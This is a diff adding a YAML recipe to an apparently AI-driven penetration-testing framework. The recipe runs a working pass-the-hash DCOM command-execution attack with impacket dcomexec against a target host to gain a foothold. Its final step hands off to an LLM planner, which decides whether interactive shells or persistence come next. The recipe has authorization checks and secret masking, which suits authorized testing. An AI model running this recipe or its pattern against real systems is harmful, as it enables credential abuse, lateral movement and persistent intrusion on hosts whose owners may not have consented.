@@ -1,0 +1,95 @@
+id: ad-dcom-exec
+match:
+  goal_type: [exploit, post]
+  asset_type: [host, ip, service]
+  prior_state:
+    - target-authorization-confirmed
+notes: "Bounded DCOM command proof against authorized {host} with impacket dcomexec. The NT hash is supplied only as the 0600 handle {hash_file}, read into a variable and never echoed. The recipe runs one short `whoami /groups` command per attempt, at most two attempts with a delay and a repeated-failure stop, and masks stdout so no hash or password can be printed. A successful proof is a foothold lead; interactive shells, persistence and reuse are planner decisions."
+vars:
+  - username
+  - domain
+  - hash_file
+noise: 4
+entry: low-priv-creds
+produces:
+  - foothold
+reversible: false
+preconditions:
+  - target-authorization-confirmed
+  - credential-handle-present
+  - dcom-reachable
+steps:
+  - tool: bash
+    params:
+      command: |
+        for b in bash impacket-dcomexec dcomexec.py nxc netexec nmap; do
+          if command -v "$b" >/dev/null 2>&1; then
+            echo "tool_$b=present"
+          else
+            echo "tool_$b=absent"
+          fi
+        done
+        if ! command -v impacket-dcomexec >/dev/null 2>&1 && ! command -v dcomexec.py >/dev/null 2>&1; then
+          echo "skip=ad-dcom-exec missing=dcomexec"
+          exit 0
+        fi
+      guard_tools: "bash impacket-dcomexec dcomexec.py nxc netexec nmap"
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 15
+    continue_on_error: false
+    transport: proxy
+  - tool: bash
+    params:
+      command: |
+        mask_secret() {
+          sed -E 's/(\$krb5(tgs|asrep)\$)[^[:space:]]+/\1***masked***/g; s/([0-9A-Fa-f]{32,64})/***masked***/g; s/([Pp]assword[[:space:]]*[:=][[:space:]]*)[^[:space:]]+/\1***masked***/g'
+        }
+        if [ ! -r "{hash_file}" ]; then
+          echo "hash_handle=absent dcom=skipped"
+          exit 0
+        fi
+        dx=""
+        for c in impacket-dcomexec dcomexec.py; do
+          command -v "$c" >/dev/null 2>&1 && { dx=$c; break; }
+        done
+        [ -n "$dx" ] || { echo "dcomexec=absent dcom=skipped"; exit 0; }
+        target="{username}@{host}"
+        if [ -n "{domain}" ]; then target="{domain}/{username}@{host}"; fi
+        h=$(tr -d '\r\n' < "{hash_file}")
+        attempt=0
+        failures=0
+        max_attempts=2
+        delay_seconds=3
+        stop_after_failures=2
+        while [ "$attempt" -lt "$max_attempts" ]; do
+          attempt=$((attempt + 1))
+          out=$(timeout 60 "$dx" -hashes ":$h" "$target" 'whoami /groups' 2>&1)
+          printf '%s\n' "$out" | mask_secret | head -n 40
+          if printf '%s' "$out" | grep -qE 'NT AUTHORITY|BUILTIN|S-1-5-'; then
+            echo "dcom_exec=ok attempts=$attempt"
+            break
+          fi
+          failures=$((failures + 1))
+          if [ "$failures" -ge "$stop_after_failures" ]; then
+            echo "dcom_stopped=repeated_failures failures=$failures attempts=$attempt"
+            break
+          fi
+          sleep "$delay_seconds"
+        done
+        echo "dcom_done=attempts=$attempt failures=$failures max_attempts=$max_attempts delay_seconds=$delay_seconds"
+      max_attempts: 2
+      delay_seconds: 3
+      stop_after_failures: 2
+    needs_llm: false
+    timeout_seconds: 180
+    continue_on_error: true
+    transport: proxy
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Use the masked DCOM command proof for {host}. If dcom_exec=ok, decide whether a bounded interactive workflow or a persistence step is in scope; record the DCOM execution as irreversible evidence and keep the credential handle out of context. If denied, decide whether a different handle is worth at most two more bounded attempts.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
